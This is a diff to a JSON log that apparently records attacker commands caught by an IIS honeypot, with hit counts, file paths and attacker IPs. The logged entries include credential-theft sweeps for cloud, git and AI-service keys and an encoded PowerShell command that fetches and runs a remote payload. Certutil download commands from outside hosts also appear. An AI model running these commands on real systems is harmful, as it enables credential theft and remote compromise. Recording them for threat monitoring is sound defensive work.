@@ -1411,9 +1411,198 @@
     {
       "command": "(whoami \u0026 hostname) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "discovery",
-      "times_seen": 45,
+      "times_seen": 51,
       "distinct_sources": 3,
       "first_seen": "2026-12-14",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 50,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 50,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 50,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 50,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 50,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(cmdkey /list) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(findstr /s /i \"AIza GOCSPX apiKey apikey\" C:\\inetpub\\*.htm C:\\inetpub\\*.html C:\\inetpub\\*.aspx) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(findstr /s /i \"AIza GOCSPX sk- gsk_ xai-\" C:\\inetpub\\*.js C:\\inetpub\\*.map) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(findstr /s /i \"sk-ant-sid sessionKeyV3 sk-ant-oat claudeAiOauth\" C:\\inetpub\\*.env C:\\inetpub\\*.json C:\\inetpub\\*.txt C:\\inetpub\\*.log C:\\inetpub\\*.ini C:\\inetpub\\*.yml C:\\inetpub\\*.yaml) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /f \"delims=\" %f in ('findstr /s /i /m \"AIza GOCSPX sk- gsk_ xai- sk-or- apiKey apikey api_key\" C:\\inetpub\\*.js 2^\u003enul') do @if %~zf LSS 1048576 type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 49,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /d %d in (C:\\Users\\*) do @findstr /i \"accessToken refreshToken claudeAiOauth\" \"%d\\.claude\\.credentials.json\" 2\u003enul) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 48,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %SystemRoot%\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 47,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 47,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (web.config) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 46,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(set) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 46,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(findstr /s /i \"Password ApiKey Secret connectionString\" C:\\inetpub\\*.json) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 45,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(findstr /s /i \"connectionString Password PWD machineKey appSettings\" C:\\inetpub\\*.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 45,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (*.json) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 45,
+      "distinct_sources": 2,
+      "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
       "answered_by": "canned"
     },
@@ -1427,198 +1616,9 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.aws\\credentials\" 2\u003enul) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 44,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /d %d in (C:\\Users\\*) do @type \"%d\\.git-credentials\" 2\u003enul) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 44,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 44,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 44,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 44,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(cmdkey /list) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(findstr /s /i \"AIza GOCSPX apiKey apikey\" C:\\inetpub\\*.htm C:\\inetpub\\*.html C:\\inetpub\\*.aspx) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(findstr /s /i \"AIza GOCSPX sk- gsk_ xai-\" C:\\inetpub\\*.js C:\\inetpub\\*.map) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(findstr /s /i \"sk-ant-sid sessionKeyV3 sk-ant-oat claudeAiOauth\" C:\\inetpub\\*.env C:\\inetpub\\*.json C:\\inetpub\\*.txt C:\\inetpub\\*.log C:\\inetpub\\*.ini C:\\inetpub\\*.yml C:\\inetpub\\*.yaml) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /f \"delims=\" %f in ('findstr /s /i /m \"AIza GOCSPX sk- gsk_ xai- sk-or- apiKey apikey api_key\" C:\\inetpub\\*.js 2^\u003enul') do @if %~zf LSS 1048576 type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /r C:\\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /r C:\\inetpub %f in (*.env .env.*) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 43,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /d %d in (C:\\Users\\*) do @findstr /i \"accessToken refreshToken claudeAiOauth\" \"%d\\.claude\\.credentials.json\" 2\u003enul) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 42,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(type %SystemRoot%\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 41,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(type C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 41,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(findstr /s /i \"Password ApiKey Secret connectionString\" C:\\inetpub\\*.json) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 40,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(findstr /s /i \"connectionString Password PWD machineKey appSettings\" C:\\inetpub\\*.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 40,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /r C:\\inetpub %f in (*.json) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 40,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(for /r C:\\inetpub %f in (web.config) do @type \"%f\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 40,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(set) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "discovery",
-      "times_seen": 40,
-      "distinct_sources": 2,
-      "first_seen": "2026-12-15",
-      "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
       "command": "(dir /s /b C:\\inetpub) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "discovery",
-      "times_seen": 38,
+      "times_seen": 43,
       "distinct_sources": 2,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
@@ -1627,8 +1627,17 @@
     {
       "command": "(type %SystemRoot%\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
-      "times_seen": 38,
+      "times_seen": 43,
       "distinct_sources": 2,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo NEMESIIS-HIT \u0026 whoami \u0026 hostname \u0026 powershell -nop -w hidden -ep bypass -enc WwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAHIAdgBlAHIAQwBlAHIAdABpAGYAaQBjAGEAdABlAFYAYQBsAGkAZABhAHQAaQBvAG4AQwBhAGwAbABiAGEAYwBrAD0AewAkAHQAcgB1AGUAfQA7ACQAdQA9ACcAaAB0AHQAcAA6AC8ALwAxADUALgAyADMANQAuADAALgA1ADIALwBjADIALgBhAHMAaAB4AD8AbwBwAD0AZwBlAHQAYgB1AGkAbABkACYAbgBhAG0AZQA9AGIAbwBvAHQALgBwAHMAMQAuAHQAeAB0ACcAOwAkAHAAPQBKAG8AaQBuAC0AUABhAHQAaAAgACQAZQBuAHYAOgBUAEUATQBQACAAJwBiAC4AcABzADEAJwA7AHQAcgB5AHsAJAB3AGMAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACQAdwBjAC4ASABlAGEAZABlAHIAcwAuAEEAZABkACgAJwBYAC0AQwAyAC0ASwBlAHkAJwAsACcANQA0ADQANAA2AGQAMAA0ADcANQAyADUAOAA1ADYAMgBjADcAOAA4ADIAYwBlADUAYgAzAGIANwA5AGMAYgA4ADkAOAA3ADgAMgAyAGYAOQA1ADkAMwBlAGYANgA0ADQANQBkAGYAZABkADMANwBkAGUAYgBjAGQANABmAGQAYQAnACkAOwAkAHcAYwAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJAB1ACwAJABwACkAfQBjAGEAdABjAGgAewB9ADsAaQBmACgAVABlAHMAdAAtAFAAYQB0AGgAIAAkAHAAKQB7AFMAdABhAHIAdAAtAFAAcgBvAGMAZQBzAHMAIABwAG8AdwBlAHIAcwBoAGUAbABsAC4AZQB4AGUAIAAtAEEAcgBnAHUAbQBlAG4AdABMAGkAcwB0ACAAQAAoACcALQBuAG8AcAAnACwAJwAtAHcAJwAsACcAaABpAGQAZABlAG4AJwAsACcALQBlAHAAJwAsACcAYgB5AHAAYQBzAHMAJwAsACcALQBGAGkAbABlACcALAAkAHAALAAnAC0AUABhAHIAZQBuAHQAJwAsACcAaAB0AHQAcAA6AC8ALwAxADUALgAyADMANQAuADAALgA1ADIALwBjADIALgBhAHMAaAB4ACcALAAnAC0AUwByAGMAJwAsACcAaAB0AHQAcAA6AC8ALwAxADUALgAyADMANQAuADAALgA1ADIAJwApACAALQBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAIABIAGkAZABkAGUAbgB9AA==",
+      "category": "discovery",
+      "times_seen": 22,
+      "distinct_sources": 1,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
       "answered_by": "canned"
@@ -2237,6 +2246,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "C:\\Windows\\System32\\certutil.exe -urlcache -split -f http://130.94.16.173/look/jvcfg_domain.json C:\\Windows\\Temp\\eg.json",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "llm"
+    },
+    {
+      "command": "C:\\Windows\\System32\\certutil.exe -urlcache -split -f https://dl.hfgjjkrewjk.com/look/jvcfg_domain.json C:\\Windows\\Temp\\eg.json",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "answered_by": "llm"
+    },
+    {
       "command": "powershell.exe -NoProfile -Command \"$d=@('C:\\inetpub\\wwwroot','C:\\inetpub\\wwwroot\\App_Data','C:\\inetpub\\wwwroot\\Content','C:\\inetpub\\wwwroot\\images','C:\\inetpub\\wwwroot\\css','C:\\inetpub\\wwwroot\\js','C:\\inetpub\\wwwroot\\uploads','C:\\inetpub\\wwwroot\\upload','C:\\inetpub\\wwwroot\\files','C:\\inetpub\\wwwroot\\userfiles','C:\\inetpub\\wwwroot\\media','C:\\inetpub\\wwwroot\\tmp','C:\\inetpub\\wwwroot\\temp');foreach($p in $d){Remove-Item -LiteralPath (Join-Path $p 'wa10c6fdd.txt') -Force -ErrorAction SilentlyContinue}\" \u003e %TEMP%\\80.o 2\u003e %TEMP%\\80.e \u0026 echo N55b70dffc2ff701f\u003e\u003e%TEMP%\\80.o",
       "category": "other",
       "times_seen": 1,
@@ -2453,7 +2480,7 @@
     {
       "path": "C:\\inetpub\\*.env",
       "kind": "environment and app settings",
-      "times_requested": 43,
+      "times_requested": 49,
       "distinct_sources": 2,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15"
@@ -3309,7 +3336,7 @@
     {
       "path": "C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config",
       "kind": "web server configuration",
-      "times_requested": 61,
+      "times_requested": 67,
       "distinct_sources": 2,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-15"
@@ -8108,6 +8135,28 @@
       "source": "observed"
     },
     {
+      "ip": "116.202.171.167",
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "requests": 110,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "13.140.245.1",
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "requests": 45,
+      "kind": "exploit",
+      "user_agents": [
+        "curl/8.5.0"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "130.12.182.25",
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -8309,6 +8358,14 @@
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
       ],
+      "source": "observed"
+    },
+    {
+      "ip": "192.42.116.67",
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "requests": 2,
+      "kind": "exploit",
       "source": "observed"
     },
     {
@@ -8786,6 +8843,14 @@
       "source": "observed"
     },
     {
+      "ip": "31.56.4.49",
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "requests": 2,
+      "kind": "exploit",
+      "source": "observed"
+    },
+    {
       "ip": "31.56.54.200",
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
@@ -8826,7 +8891,7 @@
       "ip": "46.19.138.203",
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
-      "requests": 321,
+      "requests": 628,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
@@ -9012,6 +9077,17 @@
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "91.210.146.204",
+      "first_seen": "2026-12-15",
+      "last_seen": "2026-12-15",
+      "requests": 4,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -9577,6 +9653,7 @@
     "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
     "Mozilla/5.0 (compatible; NemesIIS-PoC)",
     "Sploitus.agency/1.0",
+    "curl/8.5.0",
     "nemesiis-cve-2026-142748-c/1.0",
     "nemesiis-cve-2026-142748-poc",
     "nemesiis-scan"
